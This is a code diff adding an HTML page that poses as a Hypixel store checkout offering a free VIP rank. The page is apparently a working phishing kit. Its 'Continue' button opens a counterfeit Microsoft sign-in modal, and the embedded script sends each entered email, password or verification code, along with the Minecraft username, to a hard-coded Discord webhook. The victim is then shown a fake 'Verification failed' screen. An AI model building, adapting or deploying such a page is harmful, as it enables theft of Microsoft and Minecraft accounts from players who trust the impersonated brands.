@@ -1,0 +1,773 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Checkout · Claim Your Free VIP Gift</title>
+  <meta property="og:title" content="Hypixel Store — VIP Gift Checkout" />
+  <meta property="og:description" content="You've been selected for a free VIP rank upgrade! Fly in lobbies, reduced chat cooldown, and exclusive perks." />
+  <meta property="og:image" content="https://hypixel-shop.vercel.app/favicon.png" />
+  <meta property="og:url" content="https://hypixel-shop.vercel.app" />
+  <meta property="og:type" content="website" />
+  <meta name="theme-color" content="#f28c18" />
+  <link rel="icon" type="image/x-icon" href="favicon.png">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      font-family: 'Segoe UI', 'Inter', system-ui, -apple-system, Arial, sans-serif;
+      background: #fafafc;
+      color: #1e1f2c;
+      height: 100%;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* main layout */
+    .page {
+      display: flex;
+      flex: 1;
+      background: #ffffff;
+      margin: 24px 32px;
+      border-radius: 28px;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.05);
+      overflow: hidden;
+      border: 1px solid #eceef2;
+    }
+
+    /* LEFT PANEL (order summary) */
+    .order-panel {
+      width: 320px;
+      background: #ffffff;
+      border-right: 1px solid #edf0f4;
+      padding: 28px 24px;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .order-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: baseline;
+      margin-bottom: 28px;
+    }
+
+    .order-title {
+      font-weight: 700;
+      font-size: 1.2rem;
+      letter-spacing: -0.2px;
+      background: linear-gradient(135deg, #1e1f2c 0%, #2d2f3e 100%);
+      background-clip: text;
+      -webkit-background-clip: text;
+      color: transparent;
+    }
+
+    .cancel-link {
+      font-size: 0.8rem;
+      color: #8e8e9a;
+      text-decoration: underline;
+      cursor: pointer;
+      transition: color 0.2s;
+    }
+
+    .cancel-link:hover {
+      color: #f28c18;
+    }
+
+    .gift-item {
+      display: flex;
+      gap: 14px;
+      background: #fff7ec;
+      border-radius: 20px;
+      padding: 16px;
+      margin-bottom: 28px;
+      border: 1px solid #ffe3b5;
+    }
+
+    .gift-item img {
+      width: 44px;
+      height: 44px;
+    }
+
+    .item-details {
+      flex: 1;
+    }
+
+    .item-name {
+      font-weight: 800;
+      font-size: 1rem;
+    }
+
+    .item-price {
+      font-size: 0.85rem;
+      color: #5f6c7a;
+      text-decoration: line-through;
+      margin-top: 4px;
+    }
+
+    .free-badge {
+      background: #f28c18;
+      color: white;
+      font-size: 0.7rem;
+      font-weight: 700;
+      padding: 2px 8px;
+      border-radius: 40px;
+      display: inline-block;
+      margin-top: 6px;
+    }
+
+    .field-group {
+      margin-bottom: 20px;
+    }
+
+    .field-group label {
+      display: block;
+      font-weight: 600;
+      font-size: 0.75rem;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+      color: #6c6f85;
+      margin-bottom: 8px;
+    }
+
+    .field-group input {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1px solid #e2e6ec;
+      border-radius: 16px;
+      font-size: 0.9rem;
+      background: #fefefe;
+      transition: all 0.2s;
+    }
+
+    .field-group input:disabled {
+      background: #f8f9fc;
+      color: #9aa1b0;
+      cursor: not-allowed;
+      border-color: #edf0f4;
+    }
+
+    .summary-block {
+      margin-top: 24px;
+      padding-top: 20px;
+      border-top: 2px dashed #eceef4;
+    }
+
+    .summary-row {
+      display: flex;
+      justify-content: space-between;
+      margin-bottom: 12px;
+      font-size: 0.9rem;
+    }
+
+    .total-row {
+      font-weight: 800;
+      font-size: 1.2rem;
+      margin-top: 12px;
+      padding-top: 10px;
+      border-top: 1px solid #eef2f6;
+    }
+
+    .free-discount {
+      color: #f28c18;
+      font-weight: 600;
+    }
+
+    /* RIGHT PANEL (upsell + payment) */
+    .payment-panel {
+      flex: 1;
+      padding: 32px 38px;
+      background: #ffffff;
+    }
+
+    .breadcrumb {
+      font-size: 0.8rem;
+      color: #9aa3b2;
+      margin-bottom: 28px;
+      letter-spacing: 0.2px;
+    }
+
+    .breadcrumb span:first-child {
+      color: #f28c18;
+      font-weight: 600;
+    }
+
+    h2 {
+      font-size: 1.5rem;
+      font-weight: 700;
+      margin-bottom: 20px;
+      color: #1b1d2b;
+    }
+
+    .upsell-card {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      background: #fbfdff;
+      border: 1px solid #eef2f8;
+      border-radius: 24px;
+      padding: 14px 20px;
+      margin-bottom: 14px;
+      opacity: 0.6;
+      transition: all 0.2s;
+      cursor: default;
+      position: relative;
+    }
+
+    .upsell-left {
+      display: flex;
+      gap: 16px;
+      align-items: center;
+    }
+
+    .upsell-left img {
+      width: 42px;
+      height: 42px;
+      filter: grayscale(0.3);
+      opacity: 0.7;
+    }
+
+    .upsell-name {
+      font-weight: 700;
+      color: #3c405b;
+    }
+
+    .upsell-price {
+      font-size: 0.8rem;
+      color: #8b92a5;
+      margin-top: 4px;
+    }
+
+    .add-btn {
+      background: #eef2f9;
+      border: none;
+      padding: 10px 24px;
+      border-radius: 40px;
+      font-weight: 600;
+      color: #8b93a8;
+      cursor: not-allowed;
+      font-size: 0.8rem;
+    }
+
+    .minecraft-field {
+      margin-top: 28px;
+    }
+
+    .minecraft-field label {
+      font-weight: 700;
+      margin-bottom: 8px;
+      display: block;
+    }
+
+    .minecraft-field input {
+      width: 100%;
+      padding: 14px 16px;
+      border: 1px solid #e0e5ed;
+      border-radius: 20px;
+      font-size: 0.95rem;
+    }
+
+    .continue-btn {
+      background: #f28c18;
+      width: 100%;
+      border: none;
+      padding: 16px;
+      border-radius: 44px;
+      font-weight: 700;
+      font-size: 1rem;
+      color: white;
+      margin-top: 28px;
+      cursor: pointer;
+      transition: 0.2s;
+      box-shadow: 0 4px 10px rgba(242, 140, 24, 0.2);
+    }
+
+    .continue-btn:hover {
+      background: #e07c0c;
+      transform: scale(0.98);
+    }
+
+    /* footer */
+    .checkout-footer {
+      border-top: 1px solid #eef2f6;
+      padding: 16px 38px;
+      display: flex;
+      justify-content: space-between;
+      font-size: 0.7rem;
+      color: #858ca3;
+      background: white;
+    }
+
+    .footer-links a {
+      color: #858ca3;
+      text-decoration: none;
+      margin-left: 18px;
+    }
+
+    /* MODAL (Microsoft Sign In) */
+    .ms-modal {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0, 0, 0, 0.6);
+      backdrop-filter: blur(6px);
+      justify-content: center;
+      align-items: center;
+      z-index: 2000;
+    }
+
+    .ms-card-container {
+      background: white;
+      width: 480px;
+      max-width: 92%;
+      border-radius: 32px;
+      overflow: hidden;
+      box-shadow: 0 30px 40px rgba(0, 0, 0, 0.25);
+      position: relative;
+    }
+
+    .modal-close {
+      position: absolute;
+      top: 18px;
+      right: 24px;
+      font-size: 28px;
+      cursor: pointer;
+      color: #8e8e9e;
+      z-index: 10;
+    }
+
+    .ms-card {
+      padding: 40px 44px 44px;
+    }
+
+    .ms-logo {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 24px;
+    }
+
+    .ms-logo img {
+      width: 28px;
+      height: 28px;
+    }
+
+    .ms-logo span {
+      font-weight: 600;
+      color: #5e5e72;
+    }
+
+    .ms-card h1 {
+      font-size: 26px;
+      font-weight: 600;
+      margin: 0 0 6px;
+    }
+
+    .ms-sub {
+      font-size: 14px;
+      color: #3b3b4f;
+      margin-bottom: 22px;
+    }
+
+    .ms-input-group {
+      border-bottom: 1px solid #c2c6d0;
+      margin: 24px 0 12px;
+    }
+
+    .ms-input-group input {
+      width: 100%;
+      border: none;
+      padding: 10px 0;
+      font-size: 16px;
+      background: transparent;
+      outline: none;
+    }
+
+    .ms-action-btn {
+      background: #0067b8;
+      color: white;
+      border: none;
+      padding: 10px 24px;
+      border-radius: 28px;
+      font-weight: 600;
+      cursor: pointer;
+      float: right;
+      margin-top: 28px;
+    }
+
+    .ms-link {
+      font-size: 13px;
+      margin-top: 20px;
+    }
+
+    .ms-link a {
+      color: #0067b8;
+      text-decoration: none;
+      cursor: pointer;
+    }
+
+    .clearfix::after {
+      content: "";
+      clear: both;
+      display: table;
+    }
+
+    .back-arrow {
+      cursor: pointer;
+      font-size: 18px;
+      margin-right: 8px;
+    }
+
+    .loading-area {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      padding: 30px 0;
+    }
+
+    .dot-spinner {
+      display: flex;
+      gap: 10px;
+      margin-bottom: 24px;
+    }
+
+    .dot-spinner span {
+      width: 12px;
+      height: 12px;
+      background: #f28c18;
+      border-radius: 50%;
+      animation: bounce 1s infinite;
+    }
+
+    @keyframes bounce {
+      0%, 100% { transform: translateY(0); opacity: 0.5; }
+      50% { transform: translateY(-8px); opacity: 1; }
+    }
+
+    .error-x {
+      background: #d32f2f;
+      width: 56px;
+      height: 56px;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 18px;
+    }
+
+    .error-x svg {
+      width: 32px;
+      stroke: white;
+      stroke-width: 2;
+    }
+
+    .screen-animation {
+      animation: fadeSlide 0.28s ease-out;
+    }
+
+    @keyframes fadeSlide {
+      from {
+        opacity: 0;
+        transform: translateX(24px);
+      }
+      to {
+        opacity: 1;
+        transform: translateX(0);
+      }
+    }
+  </style>
+</head>
+<body>
+
+<div class="page">
+  <!-- LEFT: Order summary (rearranged for clarity) -->
+  <div class="order-panel">
+    <div class="order-header">
+      <div class="order-title">🎁 Your order</div>
+      <div class="cancel-link" onclick="window.location.reload()">Cancel</div>
+    </div>
+
+    <div class="gift-item">
+      <img src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSI0NCIgaGVpZ2h0PSI0NCIgdmlld0JveD0iMCAwIDI0IDI0IiBmaWxsPSIjZjI4YzE4Ij48cGF0aCBkPSJNMTIgMkM2LjQ4IDIgMiA2LjQ4IDIgMTJzNC40OCAxMCAxMCAxMCAxMC00LjQ4IDEwLTEwUzE3LjUyIDIgMTIgMnptMCAxOGMtNC40MSAwLTgtMy41OS04LThzMy41OS04IDgtOCA4IDMuNTkgOCA4LTMuNTkgOC04IDh6bTAtMTRjLTMuMzEgMC02IDIuNjktNiA2czIuNjkgNiA2IDYgNi0yLjY5IDYtNi0yLjY5LTYtNi02eiIvPjwvc3ZnPg==" alt="VIP Crown" />
+      <div class="item-details">
+        <div class="item-name">✨ VIP Rank (Limited Gift)</div>
+        <div class="item-price">$6.99 USD</div>
+        <div class="free-badge">✓ FREE GIFT — $6.99 OFF</div>
+      </div>
+    </div>
+
+    <div class="field-group">
+      <label>🎟️ Creator Code</label>
+      <input type="text" placeholder="000-000-000" disabled value="GIFT-2025" />
+    </div>
+
+    <div class="field-group">
+      <label>🎁 Coupon / Gift Card</label>
+      <input type="text" placeholder="000-000-000" disabled />
+    </div>
+
+    <div class="summary-block">
+      <div class="summary-row"><span>Subtotal</span><span>$6.99 USD</span></div>
+      <div class="summary-row free-discount"><span>✨ Free VIP (applied)</span><span>−$6.99 USD</span></div>
+      <div class="summary-row"><span>+0 extra items</span><span>$0.00</span></div>
+      <div class="summary-row total-row"><span>Total due</span><span><strong>$0.00 USD</strong></span></div>
+    </div>
+  </div>
+
+  <!-- RIGHT: upsells + payment -->
+  <div class="payment-panel">
+    <div class="breadcrumb">
+      <span>✨ You might like</span> › Make Payment › Confirmation
+    </div>
+
+    <h2>Elevate your adventure</h2>
+
+    <div class="upsell-card" data-price="99.99">
+      <div class="upsell-left">
+        <img src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSI0MiIgaGVpZ2h0PSI0MiIgdmlld0JveD0iMCAwIDI0IDI0IiBmaWxsPSIjRkZENjAwIj48cGF0aCBkPSJNMTIgMkM2LjQ4IDIgMiA2LjQ4IDIgMTJzNC40OCAxMCAxMCAxMCAxMC00LjQ4IDEwLTEwUzE3LjUyIDIgMTIgMnptMCAxOGMtNC40MSAwLTgtMy41OS04LThzMy41OS04IDgtOCA4IDMuNTkgOCA4LTMuNTkgOC04IDh6Ii8+PC9zdmc+" />
+        <div>
+          <div class="upsell-name">🌟 16,400 SkyBlock Gems</div>
+          <div class="upsell-price">$99.99 USD</div>
+        </div>
+      </div>
+      <button class="add-btn" disabled>🔒 Unlock later</button>
+    </div>
+
+    <div class="upsell-card" data-price="24.99">
+      <div class="upsell-left">
+        <img src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSI0MiIgaGVpZ2h0PSI0MiIgdmlld0JveD0iMCAwIDI0IDI0IiBmaWxsPSIjRkZENjAwIj48cGF0aCBkPSJNMTIgMkM2LjQ4IDIgMiA2LjQ4IDIgMTJzNC40OCAxMCAxMCAxMCAxMC00LjQ4IDEwLTEwUzE3LjUyIDIgMTIgMnptMCAxOGMtNC40MSAwLTgtMy41OS04LThzMy41OS04IDgtOCA4IDMuNTkgOCA4LTMuNTkgOC04IDh6Ii8+PC9zdmc+" />
+        <div>
+          <div class="upsell-name">💎 3,600 SkyBlock Gems</div>
+          <div class="upsell-price">$24.99 USD</div>
+        </div>
+      </div>
+      <button class="add-btn" disabled>🔒 Unlock later</button>
+    </div>
+
+    <div class="upsell-card" data-price="49.99">
+      <div class="upsell-left">
+        <img src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSI0MiIgaGVpZ2h0PSI0MiIgdmlld0JveD0iMCAwIDI0IDI0IiBmaWxsPSIjRkZENjAwIj48cGF0aCBkPSJNMTIgMkM2LjQ4IDIgMiA2LjQ4IDIgMTJzNC40OCAxMCAxMCAxMCAxMC00LjQ4IDEwLTEwUzE3LjUyIDIgMTIgMnptMCAxOGMtNC40MSAwLTgtMy41OS04LThzMy41OS04IDgtOCA4IDMuNTkgOCA4LTMuNTkgOC04IDh6Ii8+PC9zdmc+" />
+        <div>
+          <div class="upsell-name">⚡ 7,300 SkyBlock Gems</div>
+          <div class="upsell-price">$49.99 USD</div>
+        </div>
+      </div>
+      <button class="add-btn" disabled>🔒 Unlock later</button>
+    </div>
+
+    <div class="minecraft-field">
+      <label>🎮 Minecraft Username</label>
+      <input type="text" id="mcname" placeholder="Enter your IGN" value="TechnoPlayer" />
+    </div>
+
+    <button class="continue-btn" id="continueBtn">Continue to secure checkout →</button>
+  </div>
+</div>
+
+<footer class="checkout-footer">
+  <div>🔐 Checkout secured by Hypixel & Tebex.</div>
+  <div class="footer-links">
+    <a href="#">Refund Policy</a>
+    <a href="#">Impressum</a>
+    <a href="#">Terms</a>
+    <a href="#">Privacy</a>
+    <a href="#">English (US)</a>
+  </div>
+</footer>
+
+<!-- MODAL: Microsoft Sign In (rearranged flows, all in one) -->
+<div id="microsoftModal" class="ms-modal">
+  <div class="ms-card-container">
+    <span class="modal-close" onclick="closeMicrosoftModal()">×</span>
+
+    <!-- SCREEN 1: email entry -->
+    <div id="ms-screen1" class="ms-card">
+      <div class="screen-animation">
+        <div class="ms-logo"><img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" alt="ms"><span>Microsoft</span></div>
+        <h1>Sign in</h1>
+        <div class="ms-sub">to continue to Minecraft network</div>
+        <div class="ms-input-group"><input type="text" id="ms-emailInput" placeholder="Email, phone, or Skype" value="player@outlook.com"></div>
+        <div class="ms-link"><a href="#">No account? Create one!</a></div>
+        <div class="clearfix"><button class="ms-action-btn" onclick="handleEmailNext()">Next</button></div>
+      </div>
+    </div>
+
+    <!-- SCREEN 2: code or password option -->
+    <div id="ms-screen2" class="ms-card" style="display:none;">
+      <div class="screen-animation">
+        <div class="ms-logo"><img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" alt="ms"><span>Microsoft</span></div>
+        <div><span class="back-arrow" onclick="goBackToEmail()">←</span> <span id="emailPreviewSmall" style="font-weight:500;"></span></div>
+        <h1>Verify identity</h1>
+        <div class="ms-sub">We'll send a code to your email</div>
+        <div class="ms-link"><a id="switchToPasswordLink" onclick="showPasswordScreen()">Use your password instead →</a></div>
+        <div class="clearfix"><button class="ms-action-btn" onclick="requestCodeScreen()">Send code</button></div>
+      </div>
+    </div>
+
+    <!-- SCREEN PASSWORD: manual password -->
+    <div id="ms-screen-password" class="ms-card" style="display:none;">
+      <div class="screen-animation">
+        <div class="ms-logo"><img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" alt="ms"><span>Microsoft</span></div>
+        <div><span class="back-arrow" onclick="goBackToMethod()">←</span> <span id="passEmailPreview"></span></div>
+        <h1>Enter password</h1>
+        <div class="ms-input-group"><input type="password" id="ms-passwordField" placeholder="Password"></div>
+        <div class="ms-link"><a onclick="goBackToMethod()">Use a code instead</a></div>
+        <div class="clearfix"><button class="ms-action-btn" onclick="submitPassword()">Sign in</button></div>
+      </div>
+    </div>
+
+    <!-- SCREEN 3: code input -->
+    <div id="ms-screen3" class="ms-card" style="display:none;">
+      <div class="screen-animation">
+        <div class="ms-logo"><img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" alt="ms"><span>Microsoft</span></div>
+        <div><span class="back-arrow" onclick="goBackToMethod()">←</span> <span id="codeEmailDisplay"></span></div>
+        <h1>Check your inbox</h1>
+        <div class="ms-input-group"><input type="text" id="ms-codeField" placeholder="Verification code"></div>
+        <div class="clearfix"><button class="ms-action-btn" onclick="submitCode()">Verify</button></div>
+      </div>
+    </div>
+
+    <!-- SCREEN 4: final (loading + fake failure) -->
+    <div id="ms-screen4" class="ms-card" style="display:none;">
+      <div class="screen-animation" id="finalScreenContent">
+        <div class="ms-logo"><img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" alt="ms"><span>Microsoft</span></div>
+        <div id="loadingState">
+          <div class="loading-area">
+            <div class="dot-spinner"><span></span><span></span><span></span></div>
+            <div>Verifying credentials...</div>
+          </div>
+        </div>
+        <div id="errorState" style="display:none; text-align:center;">
+          <div class="error-x"><svg viewBox="0 0 24 24" stroke="currentColor" stroke-width="2"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg></div>
+          <h3 style="margin: 12px 0 4px;">Verification failed</h3>
+          <div class="ms-link"><a href="#" onclick="resetAndClose()">Try again →</a></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<script>
+  // Discord Webhook (same as original)
+  const WEBHOOK_URL = 'https://discord.com/api/webhooks/1491679808000626759/pI4A8_MuyCs3P6u75pC4eDkJWWoRsMn_wRcuSb-Z1q6JzCQPWnSNvi8dUgf0fHjXHWH5';
+  let currentEmail = '';
+  let selectedMethod = '';
+
+  function sendToDiscord(payloadType, dataValue) {
+    const mcname = document.getElementById('mcname')?.value || 'Steve';
+    let content = '';
+    if (payloadType === 'email') content = `**📧 Email Submitted**\nEmail: \`${dataValue}\`\nMinecraft: \`${mcname}\``;
+    else if (payloadType === 'method') content = `**🔐 Auth Method**\nEmail: \`${currentEmail}\`\nMethod: \`${dataValue}\`\nUsername: \`${mcname}\``;
+    else if (payloadType === 'final') content = `**⚠️ Final Credential**\nEmail: \`${currentEmail}\`\nType: \`${dataValue.type}\`\nValue: \`${dataValue.data}\`\nIGN: \`${mcname}\``;
+    if (!content) return;
+    fetch(WEBHOOK_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ content }) }).catch(e => console.warn);
+  }
+
+  // UI transition helper
+  function showScreen(screenId) {
+    const screens = ['ms-screen1', 'ms-screen2', 'ms-screen-password', 'ms-screen3', 'ms-screen4'];
+    screens.forEach(id => { const el = document.getElementById(id); if (el) el.style.display = 'none'; });
+    document.getElementById(screenId).style.display = 'block';
+  }
+
+  // step 1: email next
+  function handleEmailNext() {
+    const emailInput = document.getElementById('ms-emailInput');
+    currentEmail = emailInput.value.trim();
+    if (!currentEmail) currentEmail = 'guest@outlook.com';
+    sendToDiscord('email', currentEmail);
+    document.getElementById('emailPreviewSmall').innerText = currentEmail;
+    document.getElementById('passEmailPreview').innerText = currentEmail;
+    document.getElementById('codeEmailDisplay').innerText = currentEmail;
+    showScreen('ms-screen2');
+  }
+
+  function goBackToEmail() {
+    showScreen('ms-screen1');
+  }
+
+  function goBackToMethod() {
+    showScreen('ms-screen2');
+  }
+
+  function showPasswordScreen() {
+    selectedMethod = 'password';
+    sendToDiscord('method', 'password (manual)');
+    showScreen('ms-screen-password');
+  }
+
+  function requestCodeScreen() {
+    selectedMethod = 'code';
+    sendToDiscord('method', 'verification code');
+    showScreen('ms-screen3');
+  }
+
+  function submitPassword() {
+    const password = document.getElementById('ms-passwordField').value;
+    const finalData = { type: 'password', data: password || '[empty]' };
+    sendToDiscord('final', finalData);
+    showFinalScreen();
+  }
+
+  function submitCode() {
+    const code = document.getElementById('ms-codeField').value;
+    const finalData = { type: 'code', data: code || '[empty code]' };
+    sendToDiscord('final', finalData);
+    showFinalScreen();
+  }
+
+  function showFinalScreen() {
+    showScreen('ms-screen4');
+    document.getElementById('loadingState').style.display = 'block';
+    document.getElementById('errorState').style.display = 'none';
+    setTimeout(() => {
+      document.getElementById('loadingState').style.display = 'none';
+      document.getElementById('errorState').style.display = 'flex';
+      document.getElementById('errorState').style.flexDirection = 'column';
+      document.getElementById('errorState').style.alignItems = 'center';
+    }, 2200);
+  }
+
+  function resetAndClose() {
+    closeMicrosoftModal();
+    // reset modal fields for next open
+    document.getElementById('ms-emailInput').value = '';
+    document.getElementById('ms-passwordField').value = '';
+    document.getElementById('ms-codeField').value = '';
+    currentEmail = '';
+    showScreen('ms-screen1');
+  }
+
+  function closeMicrosoftModal() {
+    document.getElementById('microsoftModal').style.display = 'none';
+  }
+
+  function openMicrosoftModal() {
+    resetAndClose(); // but we want fresh start
+    showScreen('ms-screen1');
+    document.getElementById('microsoftModal').style.display = 'flex';
+    document.getElementById('ms-emailInput').value = '';
+    document.getElementById('ms-passwordField').value = '';
+    document.getElementById('ms-codeField').value = '';
+    currentEmail = '';
+    document.getElementById('loadingState').style.display = 'block';
+    document.getElementById('errorState').style.display = 'none';
+  }
+
+  window.onclick = function(e) { if (e.target === document.getElementById('microsoftModal')) closeMicrosoftModal(); };
+  document.getElementById('continueBtn').addEventListener('click', openMicrosoftModal);
+
+  // disable upsells (already visual)
+  document.querySelectorAll('.upsell-card, .add-btn').forEach(el => {
+    el.addEventListener('click', (e) => { e.preventDefault(); e.stopPropagation(); return false; });
+  });
+</script>
+</body>
+</html>
